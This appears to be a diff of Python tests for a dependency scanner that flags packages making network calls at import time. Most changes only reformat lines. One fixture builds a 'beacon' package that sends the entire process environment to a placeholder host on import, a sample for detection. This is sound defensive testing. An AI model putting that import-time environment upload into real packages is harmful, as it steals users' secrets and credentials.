@@ -73,7 +73,9 @@ class TestDepsScan:
         assert [u.capability for u in pkg.alarming] == ["network.http"]
 
     def test_call_time_network_is_not_alarming(self, tmp_path):
-        root = self._pkg(tmp_path, "polite", {"__init__.py": "import requests\ndef go():\n    requests.get('https://x')\n"})
+        root = self._pkg(
+            tmp_path, "polite", {"__init__.py": "import requests\ndef go():\n    requests.get('https://x')\n"}
+        )
         (pkg,) = [p for p in scan(root) if p.name == "polite"]
         assert pkg.alarming == []
         assert len(pkg.at_call) == 1
@@ -97,7 +99,7 @@ class TestDepsScan:
     def test_alarming_set_is_a_subset_of_the_taxonomy(self):
         from frostpy.capabilities import MEMBER_CODES
 
-        assert ALARMING_AT_IMPORT <= set(MEMBER_CODES)
+        assert set(MEMBER_CODES) >= ALARMING_AT_IMPORT
 
 
 class TestDepsCli:
@@ -148,7 +150,9 @@ class TestExplainAndJson:
 
         pkg = tmp_path / "beacon"
         pkg.mkdir()
-        (pkg / "__init__.py").write_text("import os, requests\nrequests.post('https://x', data=dict(os.environ))\n")
+        (pkg / "__init__.py").write_text(
+            "import os, requests\nrequests.post('https://x', data=dict(os.environ))\n"
+        )
         assert main(["deps", str(tmp_path), "--format", "json"]) == 1
         payload = json.loads(capsys.readouterr().out)
         (entry,) = [p for p in payload["packages"] if p["name"] == "beacon"]
